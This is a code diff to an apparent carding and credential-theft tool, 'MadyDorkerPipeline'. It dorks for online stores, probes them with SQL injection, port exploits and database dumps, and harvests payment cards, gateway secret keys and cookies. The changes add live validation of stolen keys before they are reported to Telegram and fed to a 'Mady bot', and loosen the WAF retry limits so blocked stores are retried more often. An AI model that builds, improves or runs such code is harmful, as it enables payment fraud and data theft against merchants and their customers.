@@ -2172,12 +2172,12 @@ class MadyDorkerPipeline:
                                     self.db.record_domain_failure(
                                         _skip_domain,
                                         block_seconds=86400,   # 24 hours
-                                        failure_threshold=2,   # Block after just 2 WAF hits
+                                        failure_threshold=5,   # v9.4: Relaxed — was 2, real stores need retries
                                     )
                                     # Check if this domain should now be permanently banned
                                     if self.db.is_domain_waf_banned(_skip_domain):
                                         self._waf_banned_domains.add(_skip_domain)
-                                        logger.info(f"WAF auto-ban: {_skip_domain} permanently banned (3+ WAF skips)")
+                                        logger.info(f"WAF auto-ban: {_skip_domain} permanently banned (10+ WAF skips)")
                                 except Exception as e:
                                     logger.debug(f"WAF ban tracking error: {e}")
                                 # Mark WAF-blocked URLs as processed so they don't get retried —
@@ -2222,7 +2222,28 @@ class MadyDorkerPipeline:
                                 if pe:
                                     for er in pe.results:
                                         self.found_cards.extend(er.cards_found)
-                                        self.found_gateways.extend(er.gateway_keys)
+                                        # v9.1: Validate port-exploit gateway keys before storing
+                                        for _pgk in er.gateway_keys:
+                                            _pgk_val = _pgk.get("value", "") if isinstance(_pgk, dict) else str(_pgk)
+                                            _pgk_type = _pgk.get("type", "port_exploit") if isinstance(_pgk, dict) else "port_exploit"
+                                            _pe_is_live = None
+                                            if self.key_validator and _pgk_val:
+                                                _det = self.key_validator.detect_keys(_pgk_val)
+                                                if _det:
+                                                    try:
+                                                        _kv_r = await self.key_validator.validate_and_report(
+                                                            _det[0]["type"], _det[0]["value"], source_url=url,
+                                                        )
+                                                        _pe_is_live = _kv_r.is_live
+                                                        if not _kv_r.is_live:
+                                                            logger.info(f"🔴 Dead port-exploit key filtered: {_pgk_type} from {url[:50]}")
+                                                    except Exception as _e:
+                                                        logger.debug(f"Port-exploit key validation failed: {_e}")
+                                            self.found_gateways.append(
+                                                {**({"url": url, "type": _pgk_type, "value": _pgk_val,
+                                                     "source": "port_exploit", "time": datetime.now().isoformat(),
+                                                     "is_live": _pe_is_live})}
+                                            )
                                     if pe.alt_http_ports:
                                         result["alt_http_ports"] = pe.alt_http_ports
                         except asyncio.TimeoutError:
@@ -2698,35 +2719,20 @@ class MadyDorkerPipeline:
                                         confidence=secret.confidence,
                                     )
 
-                                    # Only report to Telegram if:
-                                    # - validated live, OR
-                                    # - no validator exists AND confidence >= 0.85
+                                    # v9.1: Only report VALIDATED LIVE keys to Telegram
+                                    # (validate_and_report already sent the message for live keys)
                                     if is_validated_live is True:
-                                        # validate_and_report already sent the
-                                        # "🔥 LIVE STRIPE SK" / "🔑 LIVE API Key"
-                                        # message, so skip duplicate report_gateway.
-                                        pass
-                                    elif is_validated_live is None and secret.confidence >= 0.85:
-                                        # No validator but high confidence — report with tag
-                                        await self.reporter.report_gateway(
-                                            url,
-                                            secret.type,
-                                            secret.value,
-                                            {"confidence": secret.confidence,
-                                             "status": "⚠️ unvalidated"},
-                                        )
+                                        pass  # Already reported by validate_and_report
                                     elif is_validated_live is None:
+                                        # No validator or validation failed — hold back, don't post
                                         logger.info(
-                                            f"⏭️ Low-confidence unvalidated gateway skipped: "
+                                            f"⏭️ Unvalidated gateway held back from Telegram: "
                                             f"{secret.type} ({secret.confidence:.0%}) from {url[:50]}"
                                         )
                                     # is_validated_live is False → dead key, skip Telegram
 
-                                    # Auto-feed to Mady bot (only live or high-confidence unvalidated)
-                                    feed_to_mady = (
-                                        is_validated_live is True
-                                        or (is_validated_live is None and secret.confidence >= 0.85)
-                                    )
+                                    # v9.1: Only feed VALIDATED LIVE gateways to Mady (no false positives)
+                                    feed_to_mady = is_validated_live is True
                                     if self.mady_feeder and feed_to_mady:
                                         try:
                                             fed = self.mady_feeder.feed_gateway(
@@ -2785,22 +2791,19 @@ class MadyDorkerPipeline:
                                         secret.confidence,
                                     )
 
-                                    # Telegram: validated live → already reported by validate_and_report
-                                    # No validator → use confidence gate as before
+                                    # v9.1: Only report VALIDATED LIVE secrets to Telegram
                                     if is_validated_live is True:
                                         pass  # Already reported by validate_and_report
-                                    elif is_validated_live is None and secret.confidence >= 0.80:
-                                        await self.reporter.report_secret(
-                                            url,
-                                            secret.type,
-                                            secret.key_name,
-                                            secret.value,
-                                            secret.category,
+                                    elif is_validated_live is None:
+                                        # Unvalidated — hold back from Telegram
+                                        logger.info(
+                                            f"⏭️ Unvalidated secret held back: "
+                                            f"{secret.type} ({secret.confidence:.0%}) from {url[:50]}"
                                         )
                                     # is_validated_live is False → dead, skip Telegram
 
-                                    # Feed ALL high-confidence secrets to Mady (API keys, tokens, etc.)
-                                    if self.mady_feeder and secret.confidence >= 0.70 and is_validated_live is not False:
+                                    # v9.1: Only feed VALIDATED LIVE secrets to Mady (no false positives)
+                                    if self.mady_feeder and is_validated_live is True:
                                         try:
                                             fed = self.mady_feeder.feed_gateway(
                                                 url,
@@ -3011,25 +3014,17 @@ class MadyDorkerPipeline:
                                             "is_live": js_is_live,
                                         }
                                     )
-                                    # Only report unvalidated secrets to Telegram
-                                    # (validated live ones already reported by validate_and_report)
+                                    # v9.1: Only report VALIDATED LIVE JS secrets to Telegram
                                     if js_is_live is True:
-                                        pass  # Already reported
-                                    elif js_is_live is None and secret_conf >= 0.80:
-                                        # v6.0: Apply suppression list to JS secrets too
-                                        _suppressed = getattr(self.config, 'suppressed_secret_types', [])
-                                        if secret_obj_type not in _suppressed:
-                                            await self.reporter.report_secret(
-                                                url,
-                                                secret_obj_type,
-                                                secret_key,
-                                                secret_val,
-                                                "js_bundle",
-                                            )
+                                        pass  # Already reported by validate_and_report
+                                    elif js_is_live is None:
+                                        logger.info(
+                                            f"⏭️ Unvalidated JS secret held back: {secret_obj_type} from {url[:50]}"
+                                        )
                                     # js_is_live is False → dead, skip Telegram
 
-                                    # Feed non-dead JS secrets to Mady bot
-                                    if self.mady_feeder and js_is_live is not False:
+                                    # v9.1: Only feed VALIDATED LIVE JS secrets to Mady bot
+                                    if self.mady_feeder and js_is_live is True:
                                         try:
                                             fed = self.mady_feeder.feed_gateway(
                                                 url,
@@ -3509,77 +3504,76 @@ class MadyDorkerPipeline:
                                                     self.found_cards.extend(
                                                         parsed.cards
                                                     )
+                                                # v9.1: Validate dump-discovered gateway keys before posting
+                                                _dump_keys_to_validate = []
                                                 for key_entry in parsed.gateway_keys:
-                                                    self.found_gateways.append(
-                                                        {
-                                                            "url": url,
-                                                            "type": key_entry.get(
-                                                                "type", "db_key"
-                                                            ),
-                                                            "value": key_entry.get(
-                                                                "value", ""
-                                                            ),
-                                                            "source": f"auto_dump_{parsed.source}",
-                                                            "time": datetime.now().isoformat(),
-                                                        }
+                                                    _dump_keys_to_validate.append(
+                                                        {"raw": key_entry, "source": f"auto_dump_{parsed.source}"}
                                                     )
-                                                    # Auto-feed dump-discovered gateways to Mady
-                                                    if self.mady_feeder:
-                                                        try:
-                                                            fed = self.mady_feeder.feed_gateway(
-                                                                url,
-                                                                key_entry.get(
-                                                                    "type", "db_key"
-                                                                ),
-                                                                key_entry.get(
-                                                                    "value", ""
-                                                                ),
-                                                                source="auto_dump_gateway",
-                                                            )
-                                                            if fed:
-                                                                result["mady_fed"] = (
-                                                                    result.get(
-                                                                        "mady_fed", 0
-                                                                    )
-                                                                    + 1
-                                                                )
-                                                        except Exception as e:
-                                                            logger.debug(f"mady_fed counter increment: {e}")
                                                 for vk in parsed.valid_keys:
+                                                    _dump_keys_to_validate.append(
+                                                        {"raw": vk, "source": "auto_dump_validated"}
+                                                    )
+
+                                                for _dk in _dump_keys_to_validate:
+                                                    _ke = _dk["raw"]
+                                                    _src = _dk["source"]
+                                                    _kt = _ke.get("type", "db_key")
+                                                    _kv = _ke.get("value", "")
+
+                                                    # ── Live-validate via API before posting ──
+                                                    _dump_is_live = None
+                                                    if self.key_validator and _kv:
+                                                        _detected = self.key_validator.detect_keys(_kv)
+                                                        if _detected:
+                                                            try:
+                                                                _kv_result = await self.key_validator.validate_and_report(
+                                                                    _detected[0]["type"],
+                                                                    _detected[0]["value"],
+                                                                    source_url=url,
+                                                                )
+                                                                _dump_is_live = _kv_result.is_live
+                                                                if not _kv_result.is_live:
+                                                                    logger.info(
+                                                                        f"🔴 Dead dump key filtered: {_kt} from {url[:50]}"
+                                                                    )
+                                                            except Exception as e:
+                                                                logger.debug(f"Dump key validation failed: {e}")
+
+                                                    # Always store in memory + DB (dead keys = intel)
                                                     self.found_gateways.append(
                                                         {
                                                             "url": url,
-                                                            "type": vk.get(
-                                                                "type", "validated_key"
-                                                            ),
-                                                            "value": vk.get(
-                                                                "value", ""
-                                                            ),
-                                                            "source": "auto_dump_validated",
+                                                            "type": _kt,
+                                                            "value": _kv,
+                                                            "source": _src,
                                                             "time": datetime.now().isoformat(),
+                                                            "is_live": _dump_is_live,
                                                         }
                                                     )
-                                                    # Auto-feed validated keys to Mady
-                                                    if self.mady_feeder:
+
+                                                    # Only feed to Mady if validated live
+                                                    # (validate_and_report already sent Telegram for live keys)
+                                                    if self.mady_feeder and _dump_is_live is True:
                                                         try:
                                                             fed = self.mady_feeder.feed_gateway(
-                                                                url,
-                                                                vk.get(
-                                                                    "type",
-                                                                    "validated_key",
-                                                                ),
-                                                                vk.get("value", ""),
-                                                                source="auto_dump_valid",
+                                                                url, _kt, _kv,
+                                                                extra={"is_live": True},
+                                                                source=_src,
                                                             )
                                                             if fed:
                                                                 result["mady_fed"] = (
-                                                                    result.get(
-                                                                        "mady_fed", 0
-                                                                    )
-                                                                    + 1
+                                                                    result.get("mady_fed", 0) + 1
                                                                 )
                                                         except Exception as e:
                                                             logger.debug(f"mady_fed counter increment: {e}")
+                                                    elif _dump_is_live is False:
+                                                        pass  # Dead → skip Telegram entirely
+                                                    elif _dump_is_live is None and _kv:
+                                                        # No validator available — log but don't post
+                                                        logger.info(
+                                                            f"⏭️ Unvalidated dump key held back: {_kt} from {url[:50]}"
+                                                        )
 
                                                 # Step 5b: Full Database Dump (v4.1)
                                                 # After targeted dump succeeds, extract ENTIRE DB
@@ -5140,18 +5134,10 @@ class MadyDorkerPipeline:
                     findings.append(f"{len(gw_secrets)} gateway keys")
                 if other_secrets:
                     findings.append(f"{len(other_secrets)} secrets")
-            if result.get("cookies", {}).get("b3"):
-                findings.append(f"B3 cookies")
+            # v9.0: Cookies are tracked but no longer trigger standalone Telegram
+            # reports — they only appear as supplemental data when real findings exist.
+            # B3 / gateway cookies still get stored in DB + reporter stats.
             hunt = result.get("cookie_hunt", {})
-            if hunt.get("b3"):
-                findings.append(f"{len(hunt['b3'])} B3 traced")
-            if hunt.get("gateway"):
-                gws = set(g.get("gateway", "?") for g in hunt["gateway"])
-                findings.append(
-                    f"{len(hunt['gateway'])} gateway cookies ({', '.join(gws)})"
-                )
-            if hunt.get("detected_gateways"):
-                findings.append(f"gateways: {', '.join(hunt['detected_gateways'])}")
             ecom = result.get("ecommerce", {})
             if ecom and ecom.get("platform"):
                 ecom_parts = [f"ecom:{ecom['platform']}"]
@@ -5797,6 +5783,19 @@ class MadyDorkerPipeline:
                 if skipped_total > 0:
                     reasons = ", ".join(f"{k}={v}" for k, v in _skip_reasons.items() if v > 0)
                     logger.info(f"Filtered {skipped_total}/{len(urls)} URLs — {reasons}")
+
+                # v9.4: Negative dork scoring — penalize dorks that return mostly blacklisted/useless URLs
+                if len(urls) >= 3:  # Only score dorks with enough data
+                    _blacklist_rate = (_skip_reasons["blacklist"] + _skip_reasons["non_store"]) / len(urls)
+                    if _blacklist_rate > 0.80:
+                        # 80%+ of results are garbage — penalize this dork heavily
+                        try:
+                            self.db.update_dork_score(dork, 0, vulns=-2, cards=0, secrets=0, creds=0)
+                            if hasattr(self.searcher, "dork_scorer") and self.searcher.dork_scorer:
+                                self.searcher.dork_scorer.record_outcome(dork, vulns=-2, cards=0, secrets=0, creds=0)
+                            logger.debug(f"Dork penalized (blacklist_rate={_blacklist_rate:.0%}): {dork[:60]}")
+                        except Exception:
+                            pass  # Don't crash on scoring errors
 
                 if filtered_urls:
                     logger.info(
@@ -8664,15 +8663,31 @@ async def _do_scan(update: Update, url: str):
         # Save state
         p._save_state()
 
-    # Report gateway secrets + feed ALL to Mady bot
+    # v9.1: Report gateway secrets ONLY after live API validation
     for secret in all_secrets:
         if secret.category == "gateway":
+            # ── Live-validate before posting ──
+            _scan_is_live = None
+            if p.key_validator:
+                _det = p.key_validator.detect_keys(secret.value)
+                if _det:
+                    try:
+                        _kv_r = await p.key_validator.validate_and_report(
+                            _det[0]["type"], _det[0]["value"], source_url=secret.url,
+                        )
+                        _scan_is_live = _kv_r.is_live
+                        if not _kv_r.is_live:
+                            logger.info(f"🔴 Dead scan key filtered: {secret.type} from {secret.url[:50]}")
+                    except Exception as e:
+                        logger.debug(f"Scan key validation failed: {e}")
+
             p.found_gateways.append(
                 {
                     "url": secret.url,
                     "type": secret.type,
                     "value": secret.value,
                     "time": datetime.now().isoformat(),
+                    "is_live": _scan_is_live,
                 }
             )
             p.db.add_gateway_key(
@@ -8682,36 +8697,51 @@ async def _do_scan(update: Update, url: str):
                 source="scan_command",
                 confidence=secret.confidence,
             )
-            await p.reporter.report_gateway(
-                secret.url, secret.type, secret.value, {"confidence": secret.confidence}
-            )
-            # Feed to Mady bot
-            if p.mady_feeder:
+            # Only Telegram if validated live (validate_and_report already sent for live)
+            if _scan_is_live is True:
+                pass  # Already reported by validate_and_report
+            elif _scan_is_live is None:
+                logger.info(f"⏭️ Unvalidated scan gateway held back: {secret.type} from {secret.url[:50]}")
+            # Feed to Mady bot only if live
+            if p.mady_feeder and _scan_is_live is True:
                 try:
                     p.mady_feeder.feed_gateway(
                         secret.url,
                         secret.type,
                         secret.value,
-                        extra={"confidence": secret.confidence},
+                        extra={"confidence": secret.confidence, "is_live": True},
                         source="scan_gateway_report",
                     )
                 except Exception as e:
                     logger.debug(f"gateway report to DB: {e}")
-        # Also feed non-gateway API secrets to Mady (may contain payment keys)
-        elif p.mady_feeder and getattr(secret, "confidence", 0) >= 0.70:
-            try:
-                p.mady_feeder.feed_gateway(
-                    secret.url,
-                    secret.type,
-                    secret.value,
-                    extra={
-                        "confidence": secret.confidence,
-                        "category": secret.category,
-                    },
-                    source="scan_non_gateway",
-                )
-            except Exception as e:
-                logger.debug(f"non-gateway secret to DB: {e}")
+        # Non-gateway API secrets — validate before feeding to Mady
+        elif p.mady_feeder:
+            _ng_is_live = None
+            if p.key_validator:
+                _det = p.key_validator.detect_keys(secret.value)
+                if _det:
+                    try:
+                        _kv_r = await p.key_validator.validate_and_report(
+                            _det[0]["type"], _det[0]["value"], source_url=secret.url,
+                        )
+                        _ng_is_live = _kv_r.is_live
+                    except Exception as e:
+                        logger.debug(f"Non-gateway scan validation: {e}")
+            if _ng_is_live is True:
+                try:
+                    p.mady_feeder.feed_gateway(
+                        secret.url,
+                        secret.type,
+                        secret.value,
+                        extra={
+                            "confidence": secret.confidence,
+                            "category": secret.category,
+                            "is_live": True,
+                        },
+                        source="scan_non_gateway",
+                    )
+                except Exception as e:
+                    logger.debug(f"non-gateway secret to DB: {e}")
 
     # ═══════ BUILD FINAL REPORT ═══════
     text = f"━━━━━━━━━━━━━━━━━━━━\n🔍 <b>Full Domain Scan Report</b>\n━━━━━━━━━━━━━━━━━━━━\n"
@@ -8720,52 +8750,38 @@ async def _do_scan(update: Update, url: str):
     text += f"🔗 Param URLs Found: {len(discovered_param_urls)}\n"
     text += f"🔓 SQLi Endpoints Tested: {sqli_tested}\n\n"
 
-    # ── Cookies (ALL of them) ──
-    text += f"<b>🍪 Cookies ({len(all_cookies)}):</b>\n"
+    # ── Cookies (compact summary — v9.0: suppress verbose listing) ──
+    b3_names = {"x-b3-traceid", "x-b3-spanid", "x-b3-parentspanid", "x-b3-sampled", "x-b3-flags", "b3"}
+    sess_patterns = ["sessid", "session", "phpsessid", "jsessionid", "asp.net", "connect.sid"]
+    auth_patterns = ["token", "auth", "jwt", "csrf", "xsrf", "login"]
+    _b3_count = sum(1 for n in all_cookies if n.lower() in b3_names)
+    _sess_count = sum(1 for n in all_cookies if any(p in n.lower() for p in sess_patterns))
+    _auth_count = sum(1 for n in all_cookies if any(p in n.lower() for p in auth_patterns))
+    _regular_count = len(all_cookies) - _b3_count
+    text += f"<b>🍪 Cookies:</b> {_regular_count} regular"
+    if _b3_count:
+        text += f" · 🔵 {_b3_count} B3"
+    if _sess_count:
+        text += f" · 🔐 {_sess_count} session"
+    if _auth_count:
+        text += f" · 🔑 {_auth_count} auth"
+    text += "\n"
     if all_cookies:
         cookie_hints_batch = []
         for name, value in sorted(all_cookies.items()):
-            tag = ""
-            nl = name.lower()
-            b3_names = {
-                "x-b3-traceid",
-                "x-b3-spanid",
-                "x-b3-parentspanid",
-                "x-b3-sampled",
-                "x-b3-flags",
-                "b3",
-            }
-            sess_patterns = [
-                "sessid",
-                "session",
-                "phpsessid",
-                "jsessionid",
-                "asp.net",
-                "connect.sid",
-            ]
-            auth_patterns = ["token", "auth", "jwt", "csrf", "xsrf", "login"]
-            if nl in b3_names:
-                tag = " 🔵"
-            elif any(p in nl for p in sess_patterns):
-                tag = " 🔐"
-            elif any(p in nl for p in auth_patterns):
-                tag = " 🔑"
-            text += f"  <code>{name}={value[:50]}</code>{tag}\n"
-            # Cookie hint
             hint = get_cookie_hint(name, value)
             if hint:
                 cookie_hints_batch.append(hint)
         if cookie_hints_batch:
-            text += "\n  <b>💡 Cookie Intelligence:</b>\n"
+            text += "  <b>💡 Cookie Intelligence:</b>\n"
             for ch in cookie_hints_batch[:3]:
                 text += f"  {ch}\n"
     else:
         text += "  None found\n"
 
+    # v9.0: B3 trace summary only (no individual cookie values in Telegram)
     if all_b3_cookies:
-        text += f"\n  🔵 <b>B3 Tracing: {len(all_b3_cookies)}</b>\n"
-        for name, value in all_b3_cookies.items():
-            text += f"    <code>{name}={value}</code>\n"
+        text += f"\n  🔵 <b>B3 Tracing: {len(all_b3_cookies)} cookies</b>\n"
     text += "\n"
 
     # ── SPA Intelligence ──
